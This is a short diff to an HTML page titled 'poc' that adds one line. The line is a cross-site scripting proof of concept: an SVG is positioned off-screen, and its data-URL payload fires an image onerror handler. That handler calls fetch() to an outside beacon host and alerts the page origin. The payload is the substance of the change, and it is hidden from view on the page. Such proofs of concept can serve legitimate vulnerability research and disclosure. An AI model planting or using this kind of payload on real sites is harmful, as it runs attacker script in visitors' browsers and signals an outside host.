@@ -5,6 +5,7 @@
 <title>poc</title>
 </head>
 <body>
+<svg width="10" height="10" style="position:absolute;left:-100px;top:-100px"><use href="data:text/html,<foreignObject><img src=x onerror=&quot;fetch('https://img-air.com/base44/beacon/xss');alert('xss on '+location.origin)&quot;></foreignObject>#bbnone"></use></svg>
 <h1 id="msg">poc</h1>
 <script>
   const path = location.pathname.replace(/\/$/, "") || "/";
